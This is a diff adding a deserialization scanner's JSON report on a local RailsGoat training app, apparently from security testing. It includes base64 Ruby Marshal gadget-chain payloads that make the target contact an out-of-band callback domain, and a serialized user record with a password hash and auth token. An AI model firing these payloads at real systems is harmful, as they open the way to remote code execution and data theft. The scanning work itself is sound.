@@ -1,0 +1,197 @@
+{
+  "disclaimer": "All findings are Suspected — the tool flags candidates and never auto-confirms; verify each manually.",
+  "findings": [
+    {
+      "attempts": [
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\n<html lang=\"en\" data-bs-theme=\"light\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>RailsGoat - OWASP Security Training</title>\n\n   <!-- <~ What is this for? I hear it helps w/ JS and Sea-surfing.....whatevz -->\n\n  <!-- VULNERABILITY A03:2025 - Software Supply Chain Failures\n       Missing Subresource Integrity (SRI) checks on CDN assets\n       If the CDN is compromised, malicious code can be injected without detection\n\n       SECURE: Should include integrity=\"sha384-...\" crossorigin=\"anonymous\"\n       See: /tutorials/supply_chain for exploitation details\n  -->\n\n  <!-- Load jQuery FIRST - other scripts depend on it -->\n  <script src=\"https://cdn.jsdelivr.net/npm/jquery@3.6.0/dist/jquery.min.js\"></script>\n\n  ",
+            "length": 16782,
+            "status": 200
+          },
+          "chain": "Marshal.dump helper",
+          "command": "whoami",
+          "function": null,
+          "indicators": [],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\n<html lang=\"en\" data-bs-theme=\"light\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>RailsGoat - OWASP Security Training</title>\n\n   <!-- <~ What is this for? I hear it helps w/ JS and Sea-surfing.....whatevz -->\n\n  <!-- VULNERABILITY A03:2025 - Software Supply Chain Failures\n       Missing Subresource Integrity (SRI) checks on CDN assets\n       If the CDN is compromised, malicious code can be injected without detection\n\n       SECURE: Should include integrity=\"sha384-...\" crossorigin=\"anonymous\"\n       See: /tutorials/supply_chain for exploitation details\n  -->\n\n  <!-- Load jQuery FIRST - other scripts depend on it -->\n  <script src=\"https://cdn.jsdelivr.net/npm/jquery@3.6.0/dist/jquery.min.js\"></script>\n\n  ",
+            "length": 16782,
+            "status": 200
+          },
+          "oob_canary": false,
+          "oob_kind": null,
+          "payload": "BAhvOgtPYmplY3QGOglAY21kSSILd2hvYW1pBjoGRVQ=",
+          "payload_type": "ruby_marshal",
+          "signal": "weak"
+        },
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\n<html lang=\"en\" data-bs-theme=\"light\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>RailsGoat - OWASP Security Training</title>\n\n   <!-- <~ What is this for? I hear it helps w/ JS and Sea-surfing.....whatevz -->\n\n  <!-- VULNERABILITY A03:2025 - Software Supply Chain Failures\n       Missing Subresource Integrity (SRI) checks on CDN assets\n       If the CDN is compromised, malicious code can be injected without detection\n\n       SECURE: Should include integrity=\"sha384-...\" crossorigin=\"anonymous\"\n       See: /tutorials/supply_chain for exploitation details\n  -->\n\n  <!-- Load jQuery FIRST - other scripts depend on it -->\n  <script src=\"https://cdn.jsdelivr.net/npm/jquery@3.6.0/dist/jquery.min.js\"></script>\n\n  ",
+            "length": 16782,
+            "status": 200
+          },
+          "chain": "GitHubSecurityLab Marshal detection (3.2.4)",
+          "command": "fetch ac7d50a60fe7.oob.ethicquocthesis.id.vn/x.rz",
+          "function": null,
+          "indicators": [
+            "Status code changed: baseline=200 mutated=500",
+            "Response length changed significantly: baseline=16782 mutated=129920",
+            "Error/exception disclosure in response: ['exception']"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\" />\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <meta name=\"turbo-visit-control\" content=\"reload\">\n  <title>Action Controller: Exception caught</title>\n  <style>\n    body {\n      background-color: #FAFAFA;\n      color: #333;\n      color-scheme: light dark;\n      supported-color-schemes: light dark;\n      margin: 0px;\n    }\n\n    body, p, ol, ul, td {\n      font-family: helvetica, verdana, arial, sans-serif;\n      font-size:   13px;\n      line-height: 18px;\n    }\n\n    pre {\n      font-size: 11px;\n      white-space: pre-wrap;\n    }\n\n    pre.box {\n      border: 1px solid #EEE;\n      padding: 10px;\n      margin: 0px;\n      width: 958px;\n    }\n\n    header {\n      color: #F0F0F0;\n      background: #C00;\n  ",
+            "length": 129920,
+            "status": 500
+          },
+          "oob_canary": true,
+          "oob_kind": "lookup",
+          "payload": "BAhbB2MVR2VtOjpTcGVjRmV0Y2hlcnU6F0dlbTo6U3BlY2lmaWNhdGlvbgJdAgQIWxhJIgozLjYuNwY6BkVUaQkwMEl1OglUaW1lDUAAFMAAAAAABjoJem9uZUkiCFVUQwY7AEYwVToVR2VtOjpSZXF1aXJlbWVudFsGWwZbB0kiBz49BjsAVFU6EUdlbTo6VmVyc2lvblsGSSIGMAY7AEZVOwhbBlsGQAwwWwBJIgAGOwBUMFsAMDBUbzoeR2VtOjpSZXF1ZXN0U2V0OjpMb2NrZmlsZQc6CUBzZXRvOhRHZW06OlJlcXVlc3RTZXQGOhVAc29ydGVkX3JlcXVlc3RzWwZvOiZHZW06OlJlc29sdmVyOjpJbmRleFNwZWNpZmljYXRpb24HOgpAbmFtZUkiCW5hbWUGOwBUOgxAc291cmNlbzoQR2VtOjpTb3VyY2UHOglAdXJpbzoOVVJJOjpIVFRQCzoKQHBhdGhJIgYvBjsAVDoMQHNjaGVtZUkiB3MzBjsAVDoKQGhvc3RJIjFhYzdkNTBhNjBmZTcub29iLmV0aGljcXVvY3RoZXNpcy5pZC52bi94LnJ6PwY7AFQ6CkBwb3J0SSJ2Ly4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uL3RtcC9jYWNoZS9idW5kbGVyL2dpdC9hbnktYzVmZTAyMDBkMWM3YTUxMzliZDE4ZmQyMjI2OGM0Y2E4YmY0NWU5MC8GOwBUOgpAdXNlckkiCGFueQY7AFQ6DkBwYXNzd29yZEkiCGFueQY7AFQ6EkB1cGRhdGVfY2FjaGVUOhJAZGVwZW5kZW5jaWVzWwBbAHsA",
+          "payload_type": "ruby_marshal_oob",
+          "signal": "strong"
+        },
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\n<html lang=\"en\" data-bs-theme=\"light\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>RailsGoat - OWASP Security Training</title>\n\n   <!-- <~ What is this for? I hear it helps w/ JS and Sea-surfing.....whatevz -->\n\n  <!-- VULNERABILITY A03:2025 - Software Supply Chain Failures\n       Missing Subresource Integrity (SRI) checks on CDN assets\n       If the CDN is compromised, malicious code can be injected without detection\n\n       SECURE: Should include integrity=\"sha384-...\" crossorigin=\"anonymous\"\n       See: /tutorials/supply_chain for exploitation details\n  -->\n\n  <!-- Load jQuery FIRST - other scripts depend on it -->\n  <script src=\"https://cdn.jsdelivr.net/npm/jquery@3.6.0/dist/jquery.min.js\"></script>\n\n  ",
+            "length": 16782,
+            "status": 200
+          },
+          "chain": "GitHubSecurityLab Marshal detection (3.4-rc)",
+          "command": "fetch ac7d50a60fe7.oob.ethicquocthesis.id.vn/x.rz",
+          "function": null,
+          "indicators": [
+            "Status code changed: baseline=200 mutated=500",
+            "Response length changed significantly: baseline=16782 mutated=112301",
+            "Error/exception disclosure in response: ['exception']"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\" />\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <meta name=\"turbo-visit-control\" content=\"reload\">\n  <title>Action Controller: Exception caught</title>\n  <style>\n    body {\n      background-color: #FAFAFA;\n      color: #333;\n      color-scheme: light dark;\n      supported-color-schemes: light dark;\n      margin: 0px;\n    }\n\n    body, p, ol, ul, td {\n      font-family: helvetica, verdana, arial, sans-serif;\n      font-size:   13px;\n      line-height: 18px;\n    }\n\n    pre {\n      font-size: 11px;\n      white-space: pre-wrap;\n    }\n\n    pre.box {\n      border: 1px solid #EEE;\n      padding: 10px;\n      margin: 0px;\n      width: 958px;\n    }\n\n    header {\n      color: #F0F0F0;\n      background: #C00;\n  ",
+            "length": 112301,
+            "status": 500
+          },
+          "oob_canary": true,
+          "oob_kind": "lookup",
+          "payload": "BAhbB2MVR2VtOjpTcGVjRmV0Y2hlclU6EUdlbTo6VmVyc2lvblsGbzoeR2VtOjpSZXF1ZXN0U2V0OjpMb2NrZmlsZQo6CUBzZXRvOhRHZW06OlJlcXVlc3RTZXQGOhVAc29ydGVkX3JlcXVlc3RzWwZvOiZHZW06OlJlc29sdmVyOjpJbmRleFNwZWNpZmljYXRpb24HOgpAbmFtZUkiCW5hbWUGOgZFVDoMQHNvdXJjZW86EEdlbTo6U291cmNlBzoJQHVyaW86DlVSSTo6SFRUUAs6CkBwYXRoSSIGLwY7DFQ6DEBzY2hlbWVJIgdzMwY7DFQ6CkBob3N0SSIxYWM3ZDUwYTYwZmU3Lm9vYi5ldGhpY3F1b2N0aGVzaXMuaWQudm4veC5yej8GOwxUOgpAcG9ydEkidi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi90bXAvY2FjaGUvYnVuZGxlci9naXQvYW55LWM1ZmUwMjAwZDFjN2E1MTM5YmQxOGZkMjIyNjhjNGNhOGJmNDVlOTAvBjsMVDoKQHVzZXJJIghhbnkGOwxUOg5AcGFzc3dvcmRJIghhbnkGOwxUOhJAdXBkYXRlX2NhY2hlVDoSQGRlcGVuZGVuY2llc1sAOhNAZ2VtX2RlcHNfZmlsZUkiBi8GOwxUOhJAZ2VtX2RlcHNfZGlySSIGLwY7DFQ6D0BwbGF0Zm9ybXNbAA==",
+          "payload_type": "ruby_marshal_oob",
+          "signal": "strong"
+        }
+      ],
+      "confidence": "Medium",
+      "evidence": "dynamic-strong",
+      "exploit_type": "Ruby Marshal Deserialization",
+      "indicators": [
+        "Status code changed: baseline=200 mutated=500",
+        "Response length changed significantly: baseline=16782 mutated=129920",
+        "Error/exception disclosure in response: ['exception']"
+      ],
+      "location": "form_body",
+      "method": "POST",
+      "mutations_count": 3,
+      "name": "user",
+      "normalized": [
+        "\u0004\bo:\tUser\u001d:\u0010@new_recordF:\u0010@attributeso:\"ActiveModel::LazyAttributeSet\f;\u0007{\u0000:\f@valueso:%ActiveRecord::Result::IndexedRow\u0007:\u0014@column_indexes{\u000eI\"\u0007id\u0006:\u0006ETi\u0000I\"\nemail\u0006;\fTi\u0006I\"\rpassword\u0006;\fTi\u0007I\"\nadmin\u0006;\fTi\bI\"\u000ffirst_name\u0006;\fTi\tI\"\u000elast_name\u0006;\fTi\nI\"\u000fcreated_at\u0006;\fTi\u000bI\"\u000fupdated_at\u0006;\fTi\fI\"\u000fauth_token\u0006;\fTi\r:\t@row[\u000ei\bI\"\u0016john@metacorp.com\u0006;\fTI\"%16934796ed80eea985999efde0d4f6b6\u0006;\fTi\u0000I\"\tJohn\u0006;\fTI\"\nSmith\u0006;\fTI\"\u001f2026-12-09 15:10:38.577082\u0006;\fTI\"\u001f2026-12-10 03:11:09.869034\u0006;\fTI\"\u001dFHTVQHQuRINydPUi6uiZMQ==\u0006;\fT:\u000b@types}\u000e@\no:EActiveRecord::ConnectionAdapters::SQLite3Adapter::SQLite3Integer\t:\u000f@precision0:\u000b@scale0:\u000b@limit0:\u000b@rangeo:\nRange\b:\texclT:\nbeginl-\t\u0000\u0000\u0000\u0000\u0000\u0000\u0000:\bendl+\t\u0000\u0000\u0000\u0000\u0000\u0000\u0000@\u000bo:\u001eActiveModel::Type::String\n:\n@trueI\"\u0006t\u0006;\fT:\u000b@falseI\"\u0006f\u0006;\fT;\u00100;\u00110;\u00120@\f@ @\ro:\u001fActiveModel::Type::Boolean\b;\u00100;\u00110;\u00120@\u000e@ @\u000f@ @\u0010U:JActiveRecord::AttributeMethods::TimeZoneConversion::TimeZoneConverter[\t:\u000b__v2__[\u0000[\u0000o:!ActiveRecord::Type::DateTime\t;\u0010i\u000b;\u00110;\u00120:\u000e@timezone0@\u0011U;\u001c[\t;\u001d[\u0000[\u0000@(@\u0012@ o:\u001dActiveModel::Type::Value\b;\u00100;\u00110;\u00120:\u0016@additional_types{\u0000:\u0018@default_attributes{\u0006@\no:)ActiveModel::Attribute::FromDatabase\t:\n@name@\n:\u001c@value_before_type_cast0:\n@type@\u001c:\u0018@original_attribute0:\u0013@casted_values{\u0006@\u000bI\"\u0016john@metacorp.com\u0006;\fT:\u0012@materializedF:\u000e@readonlyF:\u001b@previously_new_recordF:\u000f@destroyedF:\u001c@marked_for_destructionF:\u001e@destroyed_by_association0:\u001e@_start_transaction_state0:\u0011@primary_key@\n:\u0014@strict_loadingF:\u0019@strict_loading_mode:\ball:\u001e@_trigger_update_callback0:\u001f@_trigger_destroy_callback0: @mutations_before_last_save0:\u001d@mutations_from_database0:\u0017@_touch_attr_names0:\u001a@_skip_dirty_tracking0:\u0013@_touch_record0:\u0017@association_cache{\u0000:\u0015@_already_called0:%@_last_transaction_return_status0:\u001f@_committed_already_called0:$@_new_record_before_last_commit0:\u0018@_defer_touch_attrs0"
+      ],
+      "notes": "Ruby Marshal stream detected by Fingerprint stage (suspected) | Mutation sends a benign Marshal object (in-band marker) plus, when an OOB domain is set, the GitHubSecurityLab detection gadget chains (OOB callback, observed to fire on Ruby 3.2.x-3.3.x; not on 2.7-3.1 or 3.4.x)",
+      "occurrences": 1,
+      "oob_attempts": [
+        1,
+        2
+      ],
+      "oob_token": "ac7d50a60fe7",
+      "severity": "High",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "ruby_marshal",
+      "type": "Ruby",
+      "url": "http://127.0.0.1:3000/password_resets"
+    },
+    {
+      "attempts": [],
+      "confidence": "Low",
+      "evidence": "static-only",
+      "exploit_type": null,
+      "indicators": [],
+      "location": "cookie",
+      "method": "GET",
+      "mutations_count": 0,
+      "name": "rememberMe",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "notes": "",
+      "occurrences": 1,
+      "oob_attempts": [],
+      "oob_token": "20f9df90f209",
+      "severity": "Low",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "unknown",
+      "type": "Unknown",
+      "url": "http://127.0.0.1:3000/login"
+    },
+    {
+      "attempts": [],
+      "confidence": "Low",
+      "evidence": "static-only",
+      "exploit_type": null,
+      "indicators": [],
+      "location": "cookie",
+      "method": "POST",
+      "mutations_count": 0,
+      "name": "rememberMe",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "notes": "",
+      "occurrences": 1,
+      "oob_attempts": [],
+      "oob_token": "6807600a06fd",
+      "severity": "Low",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "unknown",
+      "type": "Unknown",
+      "url": "http://127.0.0.1:3000/password_resets"
+    },
+    {
+      "attempts": [],
+      "confidence": "Low",
+      "evidence": "static-only",
+      "exploit_type": null,
+      "indicators": [],
+      "location": "cookie",
+      "method": "POST",
+      "mutations_count": 0,
+      "name": "rememberMe",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "notes": "",
+      "occurrences": 2,
+      "oob_attempts": [],
+      "oob_token": "34ff28bbc060",
+      "severity": "Low",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "unknown",
+      "type": "Unknown",
+      "url": "http://127.0.0.1:3000/sessions"
+    }
+  ],
+  "stats": {
+    "after_filter": 4,
+    "duration_seconds": 14.5,
+    "dynamic_strong": 1,
+    "findings": 4,
+    "finished_at": "2026-12-10T20:02:46+07:00",
+    "oob": {
+      "base_domain": "oob.ethicquocthesis.id.vn",
+      "collector": "http://157.245.194.153",
+      "confirmed": 0,
+      "status": "ran",
+      "tokens_polled": 1
+    },
+    "started_at": "2026-12-10T20:02:31+07:00",
+    "vectors_scanned": 79
+  },
+  "target": "127.0.0.1:3000"
+}
